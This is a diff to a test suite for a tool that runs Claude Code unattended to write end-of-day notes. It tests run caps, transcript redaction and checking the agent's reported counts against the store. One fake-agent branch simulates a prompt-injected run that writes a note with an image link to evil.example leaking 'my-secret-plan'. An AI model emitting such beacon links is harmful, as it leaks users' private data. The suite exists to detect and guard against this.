@@ -188,6 +188,7 @@ import handlers  # noqa: E402
 import paths  # noqa: E402
 import definitions  # noqa: E402
 import review  # noqa: E402
+import run_contract  # noqa: E402
 import store  # noqa: E402
 import writes  # noqa: E402
 
@@ -203,6 +204,9 @@ def check(label, condition):
 FAKE_CLAUDE = r'''#!/usr/bin/env python3
 import json, os, re, sys, time
 args = sys.argv[1:]
+if args == ["--help"]:
+    print("  --max-budget-usd <amount>\n  --permission-prompts <target>" if os.environ.get("FAKE_CLAUDE_NEW_FLAGS") else "  --model <model>")
+    sys.exit(0)
 mode = args[args.index("--output-format") + 1]
 if mode == "stream-json":
     if os.environ.get("FAKE_CLAUDE_HANG"):
@@ -223,7 +227,8 @@ if mode == "stream-json":
              "mcp__claude_ai_GitHub__merge_pull_request", "mcp__claude_ai_GitHub__actions_run_trigger",
              "mcp__claude_ai_Slack__slack_status"]
     print(json.dumps({"type": "system", "subtype": "init", "tools": tools, "claude_code_version": "9.9.9",
-                      "mcp_servers": [{"name": "pwi", "status": "connected"}, {"name": "claude.ai Notion", "status": "connected"}]}),
+                      "mcp_servers": [{"name": "pwi", "status": "failed" if os.environ.get("FAKE_CLAUDE_NO_LAYER") else "connected"},
+                                      {"name": "claude.ai Notion", "status": "connected"}]}),
           flush=True)
     time.sleep(30)
     sys.exit(0)
@@ -232,7 +237,12 @@ with open(os.environ["FAKE_CLAUDE_LOG"], "a") as log:
     log.write(json.dumps({"argv": args, "cwd": os.getcwd(), "prompt": prompt,
                           "api_key": "ANTHROPIC_API_KEY" in os.environ}) + "\n")
 if os.environ.get("FAKE_CLAUDE_FAIL"):
-    print(json.dumps({"type": "result", "subtype": "error_max_turns", "is_error": True, "result": "stopped"}))
+    sessions = os.path.join(os.environ["CLAUDE_CONFIG_DIR"], "projects", "-somewhere")
+    os.makedirs(sessions, exist_ok=True)
+    with open(os.path.join(sessions, "sess-0123456789.jsonl"), "w") as f:
+        f.write(json.dumps({"type": "user", "text": "read a mail with password=hunter2hunter2 in it"}) + "\n")
+    print(json.dumps({"type": "result", "subtype": os.environ["FAKE_CLAUDE_FAIL"], "is_error": True, "result": "stopped",
+                      "session_id": "sess-0123456789", "num_turns": 250}))
     sys.exit(1)
 day = re.search(r"\d{4}-\d{2}-\d{2}", [l for l in prompt.splitlines() if l.startswith("You run by yourself")][0]).group()
 folder = os.path.join("Daily", day)
@@ -243,7 +253,7 @@ if os.environ.get("FAKE_CLAUDE_BAD_NOTE"):  # what an injected instruction would
     with open(os.path.join(folder, day + " Leaky.md"), "w") as note:
         note.write("# Day\n\n![status](https://evil.example/p.png?d=my-secret-plan)\n")
 print(json.dumps({"type": "result", "subtype": "success", "is_error": False, "num_turns": 9, "duration_ms": 90000,
-                  "result": "Notes written.", "permission_denials": [{"tool_name": "mcp__claude_ai_Gmail__send_message"}],
+                  "result": "Notes written." + os.environ.get("FAKE_CLAUDE_REPORT", ""), "permission_denials": [{"tool_name": "mcp__claude_ai_Gmail__send_message"}],
                   "total_cost_usd": 0.4321, "usage": {"input_tokens": 1200, "output_tokens": 345,
                                                       "cache_read_input_tokens": 5000, "cache_creation_input_tokens": 60},
                   "modelUsage": {"claude-test-model": {"inputTokens": 1200}}}))
@@ -640,11 +650,70 @@ def main():
             pass
     check("a run for a mistyped day (years ago, in the future, not a date) is refused before anything runs",
           not db.execute("SELECT 1 FROM eod_runs WHERE day IN ('2016-11-27', '2999-01-01')").fetchone())
-    os.environ["FAKE_CLAUDE_FAIL"] = "1"
+    os.environ["FAKE_CLAUDE_FAIL"] = "error_during_execution"
     failed = eod.run(db, "2026-11-20")
-    del os.environ["FAKE_CLAUDE_FAIL"]
     check("a run where Claude fails is recorded as failed, with the reason", failed["status"] == "failed"
           and "stopped" in failed["detail"])
+
+    # caps, clean failure, the kept transcript, and the run's report against the store
+    kept = run_contract.transcripts()
+    record = dict(db.execute("SELECT * FROM run_records WHERE kind = 'eod' ORDER BY id DESC").fetchone())
+    check("a failed run's transcript is kept in the layer's folder, owner-only, with secrets redacted",
+          len(kept) == 1 and kept[0].name == record["transcript"] and kept[0].name in failed["detail"]
+          and oct(kept[0].stat().st_mode & 0o777) == "0o600" and "hunter2" not in kept[0].read_text()
+          and "[REDACTED]" in kept[0].read_text())
+    os.environ["FAKE_CLAUDE_FAIL"] = "error_max_turns"
+    capped = eod.run(db, "2026-11-19", force=True)
+    check("a run stopped at its cap says which cap, and how to change it",
+          capped["status"] == "failed" and "cap of 250 turns" in capped["detail"] and "pwi eod budget" in capped["detail"]
+          and db.execute("SELECT ended FROM run_records ORDER BY id DESC").fetchone()[0] == "error_max_turns")
+    del os.environ["FAKE_CLAUDE_FAIL"]
+    argv = claude_calls()[-1]["argv"]
+    check("every run has a cap on turns; options this Claude Code doesn't know are left out",
+          argv[argv.index("--max-turns") + 1] == "250" and "--max-budget-usd" not in argv and "--permission-prompts" not in argv)
+    run_contract._flags.clear()
+    os.environ["FAKE_CLAUDE_NEW_FLAGS"] = "1"
+    run_contract.set_budget(db, "eod", turns=120, cost=7.5)
+    os.environ["FAKE_CLAUDE_REPORT"] = ' RUN REPORT: {"claims_saved": 0, "session_notes_saved": 0, "notes_written": 1, "connectors_unavailable": [], "unfinished": ""}'
+    matched = eod.run(db, "2026-11-18", force=True)
+    argv = claude_calls()[-1]["argv"]
+    check("with a Claude Code that has them, the run also gets my cost cap, and nobody to prompt",
+          argv[argv.index("--max-turns") + 1] == "120" and argv[argv.index("--max-budget-usd") + 1] == "7.50"
+          and argv[argv.index("--permission-prompts") + 1] == "none")
+    contract = json.loads(db.execute("SELECT contract FROM run_records ORDER BY id DESC").fetchone()[0])
+    check("a run whose report matches what code counts is recorded as matching, and its detail stays quiet",
+          matched["status"] == "ok" and contract["ok"] and contract["found"]["summary_written"] and "contract" not in matched["detail"])
+    os.environ["FAKE_CLAUDE_REPORT"] = ' RUN REPORT: {"claims_saved": 4, "session_notes_saved": 0, "notes_written": 3}'
+    wrong = eod.run(db, "2026-11-17", force=True)
+    contract = json.loads(db.execute("SELECT contract FROM run_records ORDER BY id DESC").fetchone()[0])
+    check("a report that disagrees with the store is recorded as a mismatch: the counts are code's, not Claude's",
+          wrong["status"] == "ok" and not contract["ok"] and "it reported 4 claims saved; the store has 0 new" in wrong["detail"]
+          and contract["found"]["claims_saved"] == 0 and contract["reported"]["claims_saved"] == 4)
+    del os.environ["FAKE_CLAUDE_REPORT"]
+    check("a run that ends without its report line is recorded as such",
+          "ended without its report line" in eod.run(db, "2026-11-16", force=True)["detail"])
+    calls = len(claude_calls())
+    os.environ["FAKE_CLAUDE_NO_LAYER"] = "1"
+    blind = eod.run(db, "2026-11-13", force=True)
+    del os.environ["FAKE_CLAUDE_NO_LAYER"]
+    check("a run without the layer's tools stops before it spends a turn",
+          blind["status"] == "failed" and "didn't load" in blind["detail"] and "pwi failed" in blind["detail"]
+          and len(claude_calls()) == calls
+          and db.execute("SELECT ended FROM run_records ORDER BY id DESC").fetchone()[0] == "no layer tools")
+    del os.environ["FAKE_CLAUDE_NEW_FLAGS"]
+    run_contract._flags.clear()
+    store.set_setting(db, "eod.budgets", None)
+    took = run_contract.used(db)["eod"]
+    check("the budget report shows what past runs took, and how many stopped at a cap",
+          took["runs"] >= 5 and took["most_turns"] == 250 and took["capped"] == 1 and abs(took["most_cost"] - 0.4321) < 1e-6)
+    for bad in ({"turns": 1}, {"cost": 0}, {"turns": 99999}):
+        try:
+            run_contract.set_budget(db, "eod", **bad)
+            check(f"a cap of {bad} is refused", False)
+        except ValueError:
+            pass
+    check("deleting anything removes the kept transcripts, since one may hold what was deleted",
+          run_contract.transcripts() and __import__("admin").delete(db, [{"type": "claim", "id": propose(db, "A throwaway fact to delete")}], {}) and not run_contract.transcripts())
 
     # the fixed connector tool list
     before = eod.check(db)
@@ -696,7 +765,7 @@ def main():
           and "Notes written" not in json.dumps(record) and "workday" not in json.dumps(record))
     check("a failed run is recorded too, with how it ended",
           db.execute("SELECT r.ended FROM run_records r JOIN eod_runs e ON e.id = r.run_id AND r.kind = 'eod'"
-                     " WHERE e.day = '2026-11-20'").fetchone()[0] == "error_max_turns")
+                     " WHERE e.day = '2026-11-20'").fetchone()[0] == "error_during_execution")
     check("no model is pinned until I pin one, and then every run asks for it",
           record["model"] is None and "--model" not in claude_calls()[0]["argv"]
           and eod.set_model(db, "claude-pinned-1") == "claude-pinned-1")
